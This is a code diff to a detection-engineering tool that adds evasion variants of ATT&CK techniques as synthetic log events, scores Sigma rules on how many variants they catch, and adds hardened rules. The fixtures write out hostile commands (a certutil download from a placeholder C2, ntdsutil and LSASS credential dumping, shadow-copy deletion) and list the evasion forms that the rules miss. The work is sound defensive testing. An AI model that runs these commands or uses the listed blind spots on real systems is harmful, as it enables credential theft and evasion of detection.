@@ -272,6 +272,21 @@
   .lab-note code,.lab-val code{font-family:var(--mono);font-size:11.5px;color:var(--violet);background:var(--ink);padding:1px 6px;border-radius:5px;border:1px solid var(--line-soft)}
   .lab-val{margin-top:13px;font-size:12.5px;color:var(--jade);background:rgba(63,192,138,.07);border:1px solid rgba(63,192,138,.22);border-radius:7px;padding:10px 12px;line-height:1.6}
   .lab-val code{color:var(--jade)}
+  .lab-rob{font-family:var(--mono);font-size:10.5px;color:var(--amber);border:1px solid rgba(245,166,35,.35);border-radius:10px;padding:1px 7px;margin-left:2px}
+  .rob-sum{font-size:13px;color:var(--muted);line-height:1.6}
+  .rob-sum b{color:var(--amber)}
+  .varlist{list-style:none;padding:0;margin:8px 0 0;display:flex;flex-direction:column;gap:5px}
+  .varlist li{font-size:12.5px;color:var(--muted);line-height:1.55;padding-left:20px;position:relative}
+  .varlist li>b{position:absolute;left:0;font-family:var(--mono)}
+  .varlist li.hit>b{color:var(--jade)}
+  .varlist li.miss>b{color:var(--ember)}
+  .varlist .vc{font-family:var(--mono);font-size:10.5px;color:var(--cyan);margin-right:4px}
+  .varlist a{font-size:11px;color:var(--faint)}
+  .varlist em{display:block;font-style:normal;font-size:11.5px;color:var(--faint)}
+  .varlist .vh{font-family:var(--mono);font-size:10px;color:var(--violet);margin-left:6px}
+  .hardpane{font-family:var(--mono);font-size:11.5px;line-height:1.55;color:#cfd6e4;background:#0a0d13;border:1px solid var(--line);border-left:2px solid var(--jade);border-radius:7px;padding:14px;margin:8px 0 0;overflow-x:auto;white-space:pre;tab-size:2}
+  .cov-rob{font-size:12px;color:var(--muted);line-height:1.5;margin-top:12px;border-top:1px solid var(--line-soft);padding-top:10px}
+  .cov-rob b{color:var(--amber)}
 
   /* Lab tabs (pure CSS) */
   .labtabs{margin-top:14px}
@@ -2091,7 +2106,8 @@ function detProfile(id){return DET[id]||null;}
    burst (correlation rules only): copies of tp generated inside the rule's timespan, cycling the listed values.
    Placeholders: {H} host prefix, {D} domain, {U} user, {C2} C2 domain, {IP} external IP, {EXT} ransom extension,
    {HEX32} a fresh 32-char hex label, {N} the copy number. All names and addresses are reserved/documentation values.
-   tools/test/sigma_events.py executes every Sigma rule against these events: tp must match, nm must not. */
+   tools/test/sigma_events.py executes every Sigma rule against these events: tp must match, nm must not.
+   Rules in VAR (08b_variants.js) also get variant events (wk_expect: variant), built from tp[0], after the near misses. */
 const EV_ENV={
   "windows/process_creation":{EventID:1,Channel:"Microsoft-Windows-Sysmon/Operational"},
   "windows/file_event":{EventID:11,Channel:"Microsoft-Windows-Sysmon/Operational"},
@@ -2124,7 +2140,8 @@ const EVT={
  "T1055":{tp:[{SourceImage:"C:\\Users\\Public\\Libraries\\sync.exe",TargetImage:"C:\\Windows\\explorer.exe",StartFunction:"LoadLibraryW"}],
   nm:[{SourceImage:"C:\\Program Files\\NVDA\\nvda.exe",TargetImage:"C:\\Windows\\explorer.exe",StartFunction:"LoadLibraryW"}]},
  "T1003.001":{tp:[{SourceImage:"C:\\Users\\{U}\\AppData\\Local\\Temp\\pd64.exe",TargetImage:"C:\\Windows\\system32\\lsass.exe",GrantedAccess:"0x1fffff"}],
-  nm:[{SourceImage:"C:\\Users\\{U}\\AppData\\Local\\Temp\\perfhelper.exe",TargetImage:"C:\\Windows\\system32\\lsass.exe",GrantedAccess:"0x1000"}]},
+  nm:[{SourceImage:"C:\\Users\\{U}\\AppData\\Local\\Temp\\perfhelper.exe",TargetImage:"C:\\Windows\\system32\\lsass.exe",GrantedAccess:"0x1000"},
+      {SourceImage:"C:\\Windows\\System32\\svchost.exe",TargetImage:"C:\\Windows\\system32\\lsass.exe",GrantedAccess:"0x1410"}]},
  "T1003.003":{tp:[{Image:"C:\\Windows\\System32\\ntdsutil.exe",CommandLine:"ntdsutil.exe \"ac i ntds\" \"ifm\" \"create full C:\\ProgramData\\ifm\" q q"}],
   nm:[{Image:"C:\\Windows\\System32\\vssadmin.exe",CommandLine:"vssadmin.exe list shadows"}]},
  "T1558.003":{tp:[{EventID:4769,TargetUserName:"{U}@{D}",ServiceName:"svc_sql",TicketEncryptionType:"0x17",IpAddress:"::ffff:10.20.4.31",Status:"0x0"}],
@@ -2165,7 +2182,8 @@ const EVT={
  "T1105":{tp:[{Image:"C:\\Windows\\System32\\certutil.exe",CommandLine:"certutil.exe -urlcache -split -f http://{C2}/a.bin C:\\ProgramData\\a.bin"}],
   nm:[{Image:"C:\\Windows\\System32\\certutil.exe",CommandLine:"certutil.exe -verify C:\\Certs\\root.cer"}]},
  "T1219":{tp:[{Image:"C:\\Users\\{U}\\Downloads\\AnyDesk.exe",CommandLine:"\"C:\\Users\\{U}\\Downloads\\AnyDesk.exe\" --start-with-win --silent"}],
-  nm:[{Image:"C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe",CommandLine:"\"C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe\" --service"}]},
+  nm:[{Image:"C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe",CommandLine:"\"C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe\" --service"},
+      {Image:"C:\\Program Files\\Sanctioned\\NetSupport\\client32.exe",OriginalFileName:"client32.exe",CommandLine:"\"C:\\Program Files\\Sanctioned\\NetSupport\\client32.exe\""}]},
  "T1572":{tp:[{Image:"C:\\ProgramData\\cf\\cloudflared.exe",CommandLine:"cloudflared.exe tunnel --url rdp://localhost:3389"}],
   nm:[{Image:"C:\\Windows\\System32\\OpenSSH\\ssh.exe",CommandLine:"ssh.exe {U}@bastion.{D}"}]},
  "T1090.001":{tp:[{Image:"C:\\Windows\\System32\\netsh.exe",CommandLine:"netsh interface portproxy add v4tov4 listenport=8443 connectaddress=10.20.4.15 connectport=3389"}],
@@ -2224,8 +2242,9 @@ function evFill(v,ctx,n,rnd){
   return v.replace(/\{HEX32\}/g,()=>{let s="";for(let i=0;i<32;i++)s+="0123456789abcdef"[Math.floor(rnd()*16)];return s;})
           .replace(/\{N\}/g,String(n)).replace(/\{(\w+)\}/g,(m,k)=>ctx[k]!==undefined?String(ctx[k]).replace(/\[\.\]/g,"."):m);
 }
-/* Build the labelled sample events for one rule in a scenario. t0 = epoch ms for the first event. */
-function ruleEvents(id,d,t0){
+/* Build the labelled sample events for one rule in a scenario. t0 = epoch ms for the first event.
+   Variants follow the near misses, only those this scenario's actor would use; opt.soph overrides the tier (5 = all). */
+function ruleEvents(id,d,t0,opt){
   const e=EVT[id],R0=DET[id];if(!e||!R0)return [];
   const rnd=mulberry32(xmur3(d.seedStr+"|ev|"+id)());
   const host=(R0.ls.product==="windows")?d.ctx.H+"-SRV-03."+d.ctx.D:undefined;
@@ -2243,6 +2262,9 @@ function ruleEvents(id,d,t0){
   } else e.tp.forEach((ev,i)=>{out.push(mk(ev,"fire",i+1));t+=ri2(rnd,20,90)*1000;});
   t+=ri2(rnd,60,300)*1000;
   e.nm.forEach((ev,i)=>{out.push(mk(ev,"quiet",i+1));t+=ri2(rnd,20,90)*1000;});
+  varFor(id,(opt&&opt.soph)||d.soph).forEach((v,i)=>{
+    const ex={wk_variant:v.c,wk_variant_why:v.why,wk_ms:v.ms,wk_packaged_catches:v.caught};if(HARD[id])ex.wk_hardened_catches=v.hard;
+    out.push(mk(Object.assign({},e.tp[0],v.ev),"variant",i+1,ex));t+=ri2(rnd,20,90)*1000;});
   return out;
 }
 function ri2(rnd,a,b){return a+Math.floor(rnd()*(b-a+1));}
@@ -2256,6 +2278,132 @@ function scenarioEvents(d){
     const ev=ruleEvents(s.id,d,t);out.push(...ev);t=Date.parse(ev[ev.length-1]["@timestamp"])+12*60000;});
   return out;
 }
+
+/* ============ Evasion variants and rule robustness ============
+   Each packaged rule is tested against one textbook attack form (EVT tp). VAR lists other forms of the same attack:
+   the same behaviour done a different way, as a fake log event. A rule's robustness is how many of those forms it
+   still catches, counted only over the forms an actor of the scenario's sophistication would use (ms <= tier).
+   VAR[id] entries:
+     c       variant class (key of VAR_CLASS)
+     ms      minimum actor sophistication (2-5, same scale as plan steps)
+     why     what changed, in a few words
+     ref     public source for the technique
+     caught  expected result of the packaged Sigma rule (CI asserts it with pySigma, tools/test/sigma_events.py)
+     hard    expected result of the hardened Sigma rule, for rules in HARD
+     ev      fields that differ from the rule's match event (EVT[id].tp[0]); same placeholders as EVT
+   Variants are already-public techniques written as log events, not runnable payloads. They have not yet been
+   replayed on a Windows lab host, so each form says "not yet lab-run" until that is done.
+   Scores are for the Sigma rule; KQL and SPL may catch different forms. Coverage figures do not use them yet. */
+const VAR_CLASS={
+  rename:{nm:"Renamed binary",fix:"Match OriginalFileName or a hash as well as the file name (Sysmon event 1 has it; Security 4688 does not)."},
+  relocate:{nm:"Another folder",fix:"Don't depend on the folder the tool runs from."},
+  shorthand:{nm:"Switch shorthand",fix:"Match the stem of the switch, or use a regex."},
+  arg_insertion:{nm:"Inserted characters",fix:"Use a regex, or normalise the command line before matching."},
+  whitespace:{nm:"Other whitespace",fix:"Match whitespace with \\s in a regex instead of literal spaces."},
+  alt_syntax:{nm:"Equivalent syntax",fix:"Detect what the command asks for, not one way of writing it."},
+  alt_args:{nm:"Other arguments",fix:"Add a selection for the second form of the command."},
+  alt_tool:{nm:"Another tool",fix:"Add a selection per tool, or detect a lower-level event they all cause."},
+  wrapper:{nm:"Wrapper",fix:"Keep cmd and PowerShell in the child list."},
+  alt_parent:{nm:"Another parent",fix:"Widen the parent list to the servers you run."},
+  filter_abuse:{nm:"Hides in a filtered place",fix:"Filter named images or signers, not whole folders."}
+};
+const VAR={
+ "T1087.002":[
+  {c:"rename",ms:2,why:"AdFind renamed; same arguments",ref:"https://attack.mitre.org/software/S0552",caught:true,ev:{"Image": "C:\\ProgramData\\af.exe", "OriginalFileName": "AdFind.exe"}},
+  {c:"alt_syntax",ms:3,why:"Equivalent LDAP filter",ref:"https://attack.mitre.org/software/S0552",caught:false,ev:{"CommandLine": "AdFind.exe -f \"(objectClass=computer)\" -csv name operatingSystem"}},
+  {c:"alt_syntax",ms:3,why:"AdFind built-in shortcut",ref:"https://attack.mitre.org/software/S0552",caught:false,ev:{"CommandLine": "AdFind.exe -sc computers_active -csv name operatingSystem"}},
+  {c:"arg_insertion",ms:4,why:"Quote insertion (CommandLineToArgvW strips quotes)",ref:"https://github.com/wietze/windows-command-line-obfuscation",caught:false,ev:{"CommandLine": "AdFind.exe -f objectcategory=comp\"uter\" -csv name"}},
+  {c:"shorthand",ms:2,why:"Net accepts /dom for /domain",ref:"https://attack.mitre.org/techniques/T1087/002/",caught:false,ev:{"Image": "C:\\Windows\\System32\\net1.exe", "CommandLine": "net1.exe group \"domain admins\" /dom"}},
+  {c:"alt_tool",ms:3,why:"Dsquery (RSAT)",ref:"https://attack.mitre.org/techniques/T1087/002/",caught:false,ev:{"Image": "C:\\Windows\\System32\\dsquery.exe", "CommandLine": "dsquery.exe computer -limit 0"}},
+  {c:"alt_tool",ms:2,why:"AD PowerShell module",ref:"https://attack.mitre.org/techniques/T1087/002/",caught:false,ev:{"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -c Get-ADComputer -Filter * -Properties operatingSystem"}}],
+ "T1219":[
+  {c:"relocate",ms:2,why:"Same binary, other folder",ref:"https://www.cisa.gov/ncas/alerts/aa23-025a",caught:true,hard:true,ev:{"Image": "C:\\ProgramData\\AnyDesk\\AnyDesk.exe", "CommandLine": "\"C:\\ProgramData\\AnyDesk\\AnyDesk.exe\" --start-with-win --silent"}},
+  {c:"rename",ms:3,why:"Renamed portable AnyDesk",ref:"https://www.cisa.gov/ncas/alerts/aa23-025a",caught:false,hard:true,ev:{"Image": "C:\\ProgramData\\ad\\RuntimeBroker.exe", "OriginalFileName": "AnyDesk.exe", "CommandLine": "\"C:\\ProgramData\\ad\\RuntimeBroker.exe\" --start-with-win --silent"}},
+  {c:"alt_tool",ms:2,why:"NetSupport Manager client",ref:"https://www.cisa.gov/ncas/alerts/aa23-025a",caught:false,hard:true,ev:{"Image": "C:\\ProgramData\\NetSupport\\client32.exe", "CommandLine": "C:\\ProgramData\\NetSupport\\client32.exe"}},
+  {c:"alt_tool",ms:2,why:"MeshCentral agent",ref:"https://www.cisa.gov/ncas/alerts/aa23-025a",caught:false,hard:true,ev:{"Image": "C:\\Program Files\\Mesh Agent\\MeshAgent.exe", "CommandLine": "\"C:\\Program Files\\Mesh Agent\\MeshAgent.exe\""}},
+  {c:"alt_tool",ms:2,why:"TeamViewer QuickSupport",ref:"https://www.cisa.gov/ncas/alerts/aa23-025a",caught:false,hard:true,ev:{"Image": "C:\\Users\\{U}\\Downloads\\TeamViewerQS.exe", "CommandLine": "\"C:\\Users\\{U}\\Downloads\\TeamViewerQS.exe\""}},
+  {c:"filter_abuse",ms:4,why:"Dropped into the allow-listed folder (needs admin)",ref:"https://attack.mitre.org/techniques/T1219/",caught:false,hard:false,ev:{"Image": "C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe", "CommandLine": "\"C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe\" --start-with-win --silent"}}],
+ "T1560.001":[
+  {c:"alt_tool",ms:2,why:"RAR with header encryption",ref:"https://attack.mitre.org/techniques/T1560/001/",caught:true,ev:{"Image": "C:\\Program Files\\WinRAR\\Rar.exe", "CommandLine": "rar.exe a -hpTr41ning C:\\ProgramData\\out\\src.rar \\\\{H}-FS-01\\Engineering"}},
+  {c:"relocate",ms:2,why:"Standalone 7za",ref:"https://attack.mitre.org/techniques/T1560/001/",caught:true,ev:{"Image": "C:\\ProgramData\\7za.exe", "CommandLine": "7za.exe a -pTr41ning C:\\ProgramData\\out\\src.7z \\\\{H}-FS-01\\Engineering"}},
+  {c:"rename",ms:3,why:"Renamed 7za",ref:"https://attack.mitre.org/techniques/T1560/001/",caught:false,ev:{"Image": "C:\\ProgramData\\svc.exe", "OriginalFileName": "7za.exe", "CommandLine": "svc.exe a -pTr41ning C:\\ProgramData\\out\\src.7z \\\\{H}-FS-01\\Engineering"}},
+  {c:"arg_insertion",ms:3,why:"Switch wrapped in quotes",ref:"https://github.com/wietze/windows-command-line-obfuscation",caught:false,ev:{"CommandLine": "7z.exe a -tzip \"-pTr41ning\" -mhe=on C:\\ProgramData\\out\\src.zip \\\\{H}-FS-01\\Engineering"}},
+  {c:"whitespace",ms:4,why:"Tabs instead of spaces",ref:"https://github.com/wietze/windows-command-line-obfuscation",caught:false,ev:{"CommandLine": "7z.exe\ta\t-tzip\t-pTr41ning\t-mhe=on\tC:\\ProgramData\\out\\src.zip\t\\\\{H}-FS-01\\Engineering"}}],
+ "T1003.001":[
+  {c:"alt_args",ms:2,why:"Mimikatz-style minimal mask",ref:"https://attack.mitre.org/techniques/T1003/001/",caught:true,hard:true,ev:{"GrantedAccess": "0x1010"}},
+  {c:"relocate",ms:2,why:"Dumper run from Windows\\Temp",ref:"https://attack.mitre.org/techniques/T1003/001/",caught:true,hard:true,ev:{"SourceImage": "C:\\Windows\\Temp\\pd64.exe"}},
+  {c:"filter_abuse",ms:2,why:"Comsvcs.dll MiniDump via rundll32 (LOLBAS)",ref:"https://research.splunk.com/endpoint/76bb9e35-f314-4c3d-a385-83c72a13ce4e/",caught:false,hard:true,ev:{"SourceImage": "C:\\Windows\\System32\\rundll32.exe", "GrantedAccess": "0x1fffff"}},
+  {c:"filter_abuse",ms:2,why:"Signed ProcDump under Program Files",ref:"https://attack.mitre.org/techniques/T1003/001/",caught:false,hard:true,ev:{"SourceImage": "C:\\Program Files\\Sysinternals\\procdump64.exe", "GrantedAccess": "0x1fffff"}},
+  {c:"alt_args",ms:3,why:"Another read-capable mask",ref:"https://attack.mitre.org/techniques/T1003/001/",caught:false,hard:true,ev:{"GrantedAccess": "0x143a"}},
+  {c:"filter_abuse",ms:4,why:"Silent-process-exit dump through WerFault",ref:"https://attack.mitre.org/techniques/T1003/001/",caught:false,hard:true,ev:{"SourceImage": "C:\\Windows\\System32\\WerFault.exe", "GrantedAccess": "0x1fffff"}}],
+ "T1490":[
+  {c:"alt_tool",ms:2,why:"WMIC",ref:"https://attack.mitre.org/techniques/T1490/",caught:true,ev:{"Image": "C:\\Windows\\System32\\wbem\\WMIC.exe", "CommandLine": "WMIC.exe shadowcopy delete /nointeractive"}},
+  {c:"alt_tool",ms:2,why:"Bcdedit",ref:"https://attack.mitre.org/techniques/T1490/",caught:true,ev:{"Image": "C:\\Windows\\System32\\bcdedit.exe", "CommandLine": "bcdedit.exe /set {default} recoveryenabled No"}},
+  {c:"alt_tool",ms:2,why:"Wbadmin catalog",ref:"https://attack.mitre.org/techniques/T1490/",caught:true,ev:{"Image": "C:\\Windows\\System32\\wbadmin.exe", "CommandLine": "wbadmin.exe delete catalog -quiet"}},
+  {c:"alt_tool",ms:3,why:"CIM from PowerShell",ref:"https://attack.mitre.org/techniques/T1490/",caught:false,ev:{"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -c \"Get-CimInstance Win32_ShadowCopy | Remove-CimInstance\""}},
+  {c:"alt_args",ms:3,why:"Shrink storage so Windows purges copies",ref:"https://www.elastic.co/guide/en/security/current/prebuilt-rule-8-19-24-volume-shadow-copy-deleted-or-resized-via-vssadmin.html",caught:false,ev:{"CommandLine": "vssadmin.exe resize shadowstorage /for=C: /on=C: /maxsize=401MB"}},
+  {c:"alt_args",ms:3,why:"Wbadmin system-state backups",ref:"https://attack.mitre.org/techniques/T1490/",caught:false,ev:{"Image": "C:\\Windows\\System32\\wbadmin.exe", "CommandLine": "wbadmin.exe delete systemstatebackup -keepversions:0 -quiet"}}],
+ "T1505.003":[
+  {c:"wrapper",ms:2,why:"Through cmd",ref:"https://attack.mitre.org/techniques/T1505/003/",caught:true,ev:{"Image": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "cmd.exe /c whoami /all"}},
+  {c:"wrapper",ms:2,why:"Through PowerShell",ref:"https://attack.mitre.org/techniques/T1505/003/",caught:true,ev:{"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -nop -enc dwBoAG8AYQBtAGkA"}},
+  {c:"alt_tool",ms:2,why:"Web shell runs net.exe directly",ref:"https://attack.mitre.org/techniques/T1505/003/",caught:false,ev:{"Image": "C:\\Windows\\System32\\net.exe", "CommandLine": "net.exe user /domain"}},
+  {c:"alt_tool",ms:3,why:"Web shell runs nltest directly",ref:"https://attack.mitre.org/techniques/T1505/003/",caught:false,ev:{"Image": "C:\\Windows\\System32\\nltest.exe", "CommandLine": "nltest.exe /dclist:{D}"}},
+  {c:"alt_parent",ms:3,why:"Java app server started from java.exe",ref:"https://attack.mitre.org/techniques/T1505/003/",caught:false,ev:{"ParentImage": "C:\\Program Files\\Java\\jdk-21\\bin\\java.exe"}}]
+};
+/* Hardened versions of the weakest rules, shown beside the packaged rule. They are not in the Sigma rule pack. */
+const HARD={
+ "T1219":{why:"Adds OriginalFileName and three more remote-access tools.",
+  fp:["Sanctioned remote-support tools outside the allowlisted folder, such as a helpdesk NetSupport or MeshCentral install"],
+  det:R`selection_img:
+    Image|endswith:
+        - '\AnyDesk.exe'
+        - '\ScreenConnect.ClientService.exe'
+        - '\AteraAgent.exe'
+        - '\TeamViewer.exe'
+        - '\TeamViewerQS.exe'
+        - '\rustdesk.exe'
+        - '\SplashtopStreamer.exe'
+        - '\client32.exe'
+        - '\MeshAgent.exe'
+selection_pe:
+    OriginalFileName:
+        - 'AnyDesk.exe'
+        - 'TeamViewer.exe'
+        - 'client32.exe'
+        - 'MeshAgent.exe'
+        - 'rustdesk.exe'
+filter_sanctioned:
+    Image|startswith: 'C:\Program Files\Sanctioned\'`,cond:"1 of selection_* and not filter_sanctioned"},
+ "T1003.001":{why:"Filters two named system processes instead of all of System32 and Program Files, and adds mask 0x143a.",
+  fp:["EDR, backup and password-management agents and WerFault crash dumps; allowlist each by signer and path"],
+  det:R`selection:
+    TargetImage|endswith: '\lsass.exe'
+    GrantedAccess:
+        - '0x1010'
+        - '0x1410'
+        - '0x1fffff'
+        - '0x1438'
+        - '0x143a'
+filter:
+    SourceImage:
+        - 'C:\Windows\System32\svchost.exe'
+        - 'C:\Windows\System32\wininit.exe'`,cond:"selection and not filter"}
+};
+/* Forms of rule id that an actor of sophistication soph would use (all forms when soph is not given). */
+function varFor(id,soph){return (VAR[id]||[]).filter(v=>!soph||v.ms<=soph);}
+/* Robustness of rule id against an actor of sophistication soph: caught and tested forms, the missed ones,
+   and the hardened rule's count where there is one. null when the rule has no variants. */
+function robust(id,soph){
+  const vs=varFor(id,soph);if(!VAR[id])return null;
+  return {id,tested:vs.length,caught:vs.filter(v=>v.caught).length,missed:vs.filter(v=>!v.caught),
+    hard:HARD[id]?vs.filter(v=>v.hard).length:null,forms:vs};
+}
+/* Totals over the scenario's rules that have variants. */
+function robustSum(ids,soph){
+  const rs=[...new Set(ids)].map(id=>robust(id,soph)).filter(r=>r);
+  return {rules:rs.length,tested:rs.reduce((s,r)=>s+r.tested,0),caught:rs.reduce((s,r)=>s+r.caught,0),list:rs};
+}
+function robustText(r){return `catches ${r.caught} of ${r.tested} form${r.tested===1?'':'s'}`;}
 
 /* ============ External references ============ */
 function attackURL(id){const p=id.split('.');return "https://attack.mitre.org/techniques/"+p[0]+(p[1]?"/"+p[1]:"")+"/";}
@@ -2600,11 +2748,18 @@ function render(d){
     {t:"Network / Host Artifacts",c:d.flat.filter(s=>DET[s.id]&&DET[s.id].pyr==='Artifact').length+cnt(x=>/JA4|extension|Caller|Sender/.test(x.t)),pain:"Annoying",w:66,col:"var(--amber)"},
     {t:"Domain Names",c:cnt(x=>/domain/i.test(x.t)),pain:"Simple",w:80,col:"#ff9a5c"},{t:"IP Addresses",c:cnt(x=>/IPv|ASN/.test(x.t)),pain:"Easy",w:90,col:"#ff7a5c"},{t:"Hash Values",c:cnt(x=>x.t==='SHA-256'),pain:"Trivial",w:100,col:"var(--ember)"}];
   const pyrHTML=pyr.map(p=>`<div class="ptier" style="width:${p.w}%;background:linear-gradient(90deg,${p.col}22,${p.col}0d);border-color:${p.col}66"><span class="pt-l">${p.t}</span><span class="pt-r"><b style="color:${p.col}">${p.c}</b> · ${p.pain}</span></div>`).join('');
+  /* evasion variants: how many forms of each attack the Sigma rule still catches, for this actor's tier */
+  const rob=robustSum(d.steps.filter(s=>DET[s.id]).map(s=>s.id),d.soph);
+  const robHTML=(id)=>{const r=robust(id,d.soph);if(!r||!r.tested)return '';const nm=(EVT[id]&&EVT[id].nm.length)||0,more=varFor(id).length-r.tested;
+    const forms=r.forms.map(v=>`<li class="${v.caught?'hit':'miss'}"><b>${v.caught?'✓':'✗'}</b><span class="vc">${esc(VAR_CLASS[v.c].nm)}</span> ${esc(v.why)} <a href="${esc(v.ref)}" target="_blank" rel="noopener">source</a>${v.caught?'':`<em>Fix: ${esc(VAR_CLASS[v.c].fix)}</em>`}${HARD[id]?`<span class="vh">${v.hard?'hardened ✓':'hardened ✗'}</span>`:''}</li>`).join('');
+    const hard=HARD[id]?`<div class="lab-sec"><span class="k">Hardened rule (not in the rule pack)</span><div class="strategy">${esc(HARD[id].why)} It ${robustText({caught:r.hard,tested:r.tested})}, and 0 of ${nm} near misses fire. False positives to expect: ${esc(HARD[id].fp.join('; '))}.</div><pre class="hardpane">${esc(buildSigma(id,d,true))}</pre></div>`:'';
+    return `<div class="lab-sec"><span class="k">Evasion variants · Tier ${d.soph} actor</span><div class="rob-sum">The Sigma rule <b>${robustText(r)}</b> this actor would use, and 0 of ${nm} near misses fire.${more>0?` ${more} more form${more===1?' is':'s are'} used by higher-tier actors.`:''}</div>
+      <ul class="varlist">${forms}</ul><div class="lab-note">These are other ways to do the same attack, written as log events and checked against the Sigma rule before every release. They have not yet been replayed on a Windows lab host. The count covers the forms WetKoala tests, not every way round the rule; KQL and SPL may catch different forms.</div></div>${hard}`;};
   /* detection lab */
   const lab=d.steps.map((s,i)=>{
     const prof=DET[s.id],cv=techCov(s.id,d.level),col=covColor(cv.score);
     const custom=covEff().mode==='custom';const sources=s.t.src.map(k=>`<li>${esc(SRC[k].n)} <em style="color:var(--faint)">· ${custom?'yours: '+COV_STATE_NM[stateOf(srcAvail(d.level,k))].toLowerCase():'L'+d.level+' availability '+Math.round(srcAvail(d.level,k)*100)+'%'}</em></li>`).join('');
-    const head=`<summary><span class="lab-dot" style="background:${col}"></span><span class="lab-id">${s.id}</span><span class="lab-nm">${esc(s.nm)}</span><span class="lab-tac">${s.tacNm}</span><span class="lab-cov" style="color:${col}" title="from ${originText(cv.origin)}">${cv.score}%</span></summary>`;
+    const head=`<summary><span class="lab-dot" style="background:${col}"></span><span class="lab-id">${s.id}</span><span class="lab-nm">${esc(s.nm)}</span><span class="lab-tac">${s.tacNm}</span><span class="lab-cov" style="color:${col}" title="from ${originText(cv.origin)}">${cv.score}%</span>${(r=>r&&r.tested?`<span class="lab-rob" title="The Sigma rule ${robustText(r)} a Tier ${d.soph} actor would use">${r.caught}/${r.tested} forms</span>`:'')(robust(s.id,d.soph))}</summary>`;
     const mits=s.t.mit.map(m=>`<a href="${mitURL(m)}" target="_blank" rel="noopener">${m}</a> ${esc(MIT[m]||'')}`).join(' · ');
     if(prof){
       return `<details class="lab">${head}<div class="lab-body">
@@ -2612,6 +2767,7 @@ function render(d){
         <div class="lab-sec"><span class="k">Synthetic telemetry (this event matches the rule)</span><div class="logsample">${esc(fill(prof.log,d.ctx))}</div></div>
         <div class="labtabs"><input type="radio" id="ts${i}" name="tab${i}" checked><label for="ts${i}">Sigma</label><input type="radio" id="tk${i}" name="tab${i}"><label for="tk${i}">KQL (Sentinel / Defender)</label><input type="radio" id="tp${i}" name="tab${i}"><label for="tp${i}">Splunk SPL</label>
           <pre class="pane">${esc(buildSigma(s.id,d))}</pre><pre class="pane">${esc(fill(prof.kql,d.ctx))}</pre><pre class="pane">${esc(fill(prof.spl,d.ctx))}</pre></div>
+        ${robHTML(s.id)}
         <div class="lab-sec"><span class="k">Mitigations</span><div class="strategy">${mits}</div></div>
         ${hasAtomic(s.id)?`<div class="lab-val">Close the loop: run <code>Invoke-AtomicTest ${s.id}</code> in an isolated lab, confirm the rule fires, then tune false positives.</div>`:`<div class="lab-note">No Atomic Red Team test exists for ${s.id}. Validate with a vetted manual procedure or BAS content.</div>`}
       </div></details>`;
@@ -2701,10 +2857,10 @@ Estimated visibility across mapped behaviors: ${overall}%. ${firstTxt.replace(/<
       <div><div class="mat-k">Coverage of this campaign by maturity level</div><div class="bars ladder">${ladder}</div></div>
       <div><div class="mat-k">Highest-value telemetry investments from L${d.level}</div><ul class="gaplist uplift">${upHTML}</ul></div></div>
       <div class="pyr-note">Model: each behavior's visibility is the best of its telemetry sources' typical availability at that level, discounted 40% where no packaged rule exists. It is a planning heuristic, not a measurement. Validate with the emulation plan.</div></div>
-    <div class="card col-5"><h3>Coverage by Tactic<span class="idx">${covActive()?'YOUR COVERAGE':'AT L'+d.level}</span></h3><div class="cov-top">${ringSVG(overall,covColor(overall))}<div><div class="cov-big">${overall}%</div><div class="cov-sub">estimated visibility of<br>this campaign (${esc(covBasis(d))})</div></div></div><div class="bars" style="margin-top:16px">${covBars}</div></div>
+    <div class="card col-5"><h3>Coverage by Tactic<span class="idx">${covActive()?'YOUR COVERAGE':'AT L'+d.level}</span></h3><div class="cov-top">${ringSVG(overall,covColor(overall))}<div><div class="cov-big">${overall}%</div><div class="cov-sub">estimated visibility of<br>this campaign (${esc(covBasis(d))})</div></div></div>${rob.tested?`<div class="cov-rob">Rule robustness: the ${rob.rules} packaged Sigma rule${rob.rules===1?'':'s'} with evasion variants catch${rob.rules===1?'es':''} <b>${rob.caught} of ${rob.tested}</b> forms this Tier ${d.soph} actor would use. The coverage figure above does not count this yet.</div>`:''}<div class="bars" style="margin-top:16px">${covBars}</div></div>
     <div class="card col-7"><h3>Pyramid of Pain<span class="idx">WHERE DETECTION HURTS THE ADVERSARY MOST</span></h3><div class="pyramid">${pyrHTML}</div>
       <div class="pyr-note">Detections on <b style="color:var(--jade)">TTPs</b> and <b>tools</b> force the adversary to retool; those on <b style="color:var(--ember)">hashes, IPs and domains</b> are trivially swapped.</div></div>
-    <div class="card col-12"><h3>Detection Lab<span class="idx">${d.steps.length} STEPS · ${d.steps.filter(s=>DET[s.id]).length} WITH PACKAGED RULES</span></h3><div class="lab-note" style="margin:-4px 0 12px">Test the rules without a live attack: <b>Sample Logs (NDJSON)</b> in the export bar has events for every packaged rule in this scenario. Events marked <code>wk_expect: fire</code> should match the rule and <code>wk_expect: quiet</code> are near misses that should not. Each Sigma rule is run against its own events before every release.</div><div class="lablist">${lab}</div></div>
+    <div class="card col-12"><h3>Detection Lab<span class="idx">${d.steps.length} STEPS · ${d.steps.filter(s=>DET[s.id]).length} WITH PACKAGED RULES</span></h3><div class="lab-note" style="margin:-4px 0 12px">Test the rules without a live attack: <b>Sample Logs (NDJSON)</b> in the export bar has events for every packaged rule in this scenario. Events marked <code>wk_expect: fire</code> should match the rule and <code>wk_expect: quiet</code> are near misses that should not. Each Sigma rule is run against its own events before every release.${rob.tested?` Rules with <b>forms</b> beside their score also have <code>wk_expect: variant</code> events: other forms of the same attack, with <code>wk_packaged_catches</code> saying whether the rule catches each one. In this scenario those rules catch ${rob.caught} of ${rob.tested} forms.`:''}</div><div class="lablist">${lab}</div></div>
   </div>
   <div class="grid panel" data-panel="exercise" role="tabpanel">
     <div class="card col-12" id="scCard"><h3>Exercise Scorecard<span class="idx">RED AND BLUE RESULTS · ${d.steps.length} STEPS · SAVED IN THIS BROWSER</span></h3>${scorecardHTML(d)}</div>
